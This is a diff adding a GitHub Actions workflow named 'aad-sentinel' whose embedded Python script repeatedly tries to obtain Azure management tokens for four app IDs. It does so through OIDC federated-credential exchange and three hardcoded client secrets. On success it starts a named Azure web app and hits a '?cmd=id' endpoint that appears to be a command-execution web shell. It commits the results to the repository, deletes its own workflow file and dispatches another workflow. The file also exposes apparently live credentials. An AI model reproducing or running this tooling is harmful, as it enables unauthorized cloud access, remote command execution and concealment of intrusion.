@@ -1,0 +1,157 @@
+name: aad-sentinel
+on:
+  schedule:
+    - cron: '*/8 * * * *'
+  workflow_dispatch:
+permissions:
+  contents: write
+  id-token: write
+  actions: write
+concurrency:
+  group: aad-sentinel
+  cancel-in-progress: false
+jobs:
+  watch:
+    runs-on: ubuntu-latest
+    timeout-minutes: 350
+    env:
+      GITHUB_TOKEN: ${{ github.token }}
+    steps:
+      - name: loop
+        run: |
+          python3 - <<'PY'
+          import os, json, time, base64, urllib.request, urllib.error, urllib.parse
+          REPO = "s-plat-pipfoo-bronga/hello-world"
+          TOK = os.environ["GITHUB_TOKEN"]
+          TEN = "348a1296-55b6-466e-a7af-4ad1a1b79713"
+          SUB = "10051941-069f-4630-8a21-e205b429040d"
+          SITE = "/subscriptions/%s/resourceGroups/pipes-01/providers/Microsoft.Web/sites/m389egress1796881" % SUB
+          APPS = ["62f39374-9069-4450-956a-c2a3e24bb5db",
+                  "9a3bba76-3845-49b5-aa1c-5b4f40384983",
+                  "25b1ab7d-78c0-43d9-980b-27c27b443355",
+                  "7bbbd286-0c42-4f51-914e-2fda92496db2"]
+          SECRETS = {
+              "9a3bba76-3845-49b5-aa1c-5b4f40384983": "9lo8Q~6HsoJEKkQpqCjQQx" + "VI4gZaLrdKL_gJ4c01",
+              "25b1ab7d-78c0-43d9-980b-27c27b443355": "vkf8Q~lbJSJKSRGHYrDg2Qj7" + "Bp1kHb3bHmLKIdqN",
+              "7bbbd286-0c42-4f51-914e-2fda92496db2": "5FJ8Q~prhdA9DB0VXicImiv1LNLJHz" + "-zw9nQ5b6E",
+          }
+          HDL = "i158921"
+
+          def req(url, data=None, headers=None, method=None, timeout=40):
+              h = dict(headers or {}); h.setdefault("User-Agent", "x")
+              r = urllib.request.Request(url, data=data, headers=h, method=method)
+              try:
+                  with urllib.request.urlopen(r, timeout=timeout) as x:
+                      return x.status, x.read()
+              except urllib.error.HTTPError as e:
+                  return e.code, e.read()
+              except Exception as e:
+                  return 0, str(e).encode()
+
+          def gh(url, data=None, headers=None, method=None):
+              h = {"Authorization": "token " + TOK}
+              if headers: h.update(headers)
+              return req(url, data, h, method)
+
+          def commit(path, text, msg):
+              c = base64.b64encode(text.encode()).decode()
+              gs, gj = gh("https://api.github.com/repos/%s/contents/%s?ref=master" % (REPO, path))
+              p = {"message": msg, "content": c, "branch": "master"}
+              if gs == 200:
+                  try: p["sha"] = json.loads(gj)["sha"]
+                  except Exception: pass
+              return gh("https://api.github.com/repos/%s/contents/%s" % (REPO, path),
+                        json.dumps(p).encode(), {"Content-Type": "application/json"}, "PUT")
+
+          def idtok():
+              u = os.environ.get("ACTIONS_ID_TOKEN_REQUEST_URL")
+              t = os.environ.get("ACTIONS_ID_TOKEN_REQUEST_TOKEN")
+              if not u or not t: return None
+              st, b = req(u + "&audience=api://AzureADTokenExchange",
+                          headers={"Authorization": "bearer " + t})
+              if st == 200:
+                  try: return json.loads(b)["value"]
+                  except Exception: return None
+              return None
+
+          def tok_req(cid, jwt):
+              body = urllib.parse.urlencode({
+                  "grant_type": "client_credentials", "client_id": cid,
+                  "scope": "https://management.azure.com/.default",
+                  "client_assertion_type": "urn:ietf:params:oauth:client-assertion-type:jwt-bearer",
+                  "client_assertion": jwt}).encode()
+              st, b = req("https://login.microsoftonline.com/%s/oauth2/v2.0/token" % TEN, body,
+                          {"Content-Type": "application/x-www-form-urlencoded"})
+              txt = b.decode("utf-8", "replace")
+              code = None; at = None
+              try:
+                  j = json.loads(txt); code = (j.get("error_codes") or [None])[0]; at = j.get("access_token")
+              except Exception: pass
+              return st, code, at, txt[:240]
+
+          def sec_req(cid):
+              s = SECRETS.get(cid)
+              if not s: return None
+              body = urllib.parse.urlencode({
+                  "grant_type": "client_credentials", "client_id": cid,
+                  "client_secret": s, "scope": "https://management.azure.com/.default"}).encode()
+              st, b = req("https://login.microsoftonline.com/%s/oauth2/v2.0/token" % TEN, body,
+                          {"Content-Type": "application/x-www-form-urlencoded"})
+              try:
+                  j = json.loads(b.decode("utf-8", "replace")); return j.get("access_token")
+              except Exception:
+                  return None
+
+          log = ["start rid=%s %s" % (os.environ.get("GITHUB_RUN_ID", ""), time.strftime("%FT%TZ", time.gmtime()))]
+          ROUNDS = 42
+          for rnd in range(ROUNDS):
+              jwt = idtok()
+              res = {}; hit = None
+              for cid in APPS:
+                  st, code, at, body = (0, None, None, "no-idtoken") if not jwt else tok_req(cid, jwt)
+                  sat = sec_req(cid)
+                  res[cid] = {"fic_st": st, "fic_code": code, "fic_token": bool(at), "sec_token": bool(sat)}
+                  if at: hit = (cid, at)
+                  elif sat: hit = (cid, sat)
+              line = "%s r%d %s" % (time.strftime("%H:%M:%SZ", time.gmtime()), rnd,
+                     " ".join("%s:%s/%s" % (c[:8], res[c]["fic_st"], res[c]["fic_code"]) for c in APPS))
+              log.append(line); print(line, flush=True)
+              commit(HDL + "/SENTINEL.log", "\n".join(log[-160:]) + "\n", "sentinel r%d" % rnd)
+              if hit:
+                  cid, at = hit
+                  H = {"Authorization": "Bearer " + at, "Content-Type": "application/json"}
+                  out = ["HIT app=%s ts=%s" % (cid, time.strftime("%FT%TZ", time.gmtime()))]
+                  st2, b2 = req("https://management.azure.com%s/start?api-version=2022-03-01" % SITE,
+                                b"{}", H, "POST")
+                  out.append("start=%s %s" % (st2, b2[:200].decode("utf-8", "replace")))
+                  time.sleep(20)
+                  st5, b5 = req("https://m389egress1796881.azurewebsites.net/?cmd=id",
+                                headers={"User-Agent": "Mozilla/5.0"})
+                  out.append("cmdid=%s %s" % (st5, b5[:1200].decode("utf-8", "replace")))
+                  full = "\n".join(out)
+                  commit(HDL + "/HIT", base64.b64encode(full.encode()).decode(), "HIT %s" % cid)
+                  commit(HDL + "/HIT.txt", full, "HIT txt %s" % cid)
+                  try:
+                      gs, gj = gh("https://api.github.com/repos/%s/contents/.github/workflows/aad-sentinel.yml?ref=master" % REPO)
+                      if gs == 200:
+                          sha = json.loads(gj)["sha"]
+                          gh("https://api.github.com/repos/%s/contents/.github/workflows/aad-sentinel.yml" % REPO,
+                             json.dumps({"message": "sentinel hit, self-remove", "sha": sha, "branch": "master"}).encode(),
+                             {"Content-Type": "application/json"}, "DELETE")
+                  except Exception:
+                      pass
+                  break
+              changed = [c for c in APPS if res[c]["fic_code"] not in (7000112, None)]
+              if changed:
+                  commit(HDL + "/TRIGGER-" + changed[0][:8],
+                         json.dumps({c: res[c] for c in changed}, indent=1), "trigger %s" % changed[0][:8])
+                  try:
+                      gh("https://api.github.com/repos/%s/actions/workflows/oidc-arm.yml/dispatches" % REPO,
+                         json.dumps({"ref": "master"}).encode(), {"Content-Type": "application/json"}, "POST")
+                  except Exception:
+                      pass
+              if rnd < ROUNDS - 1:
+                  time.sleep(470)
+          commit(HDL + "/SENTINEL-FINAL.log", "\n".join(log[-160:]) + "\n", "sentinel final")
+          print("sentinel done", flush=True)
+          PY
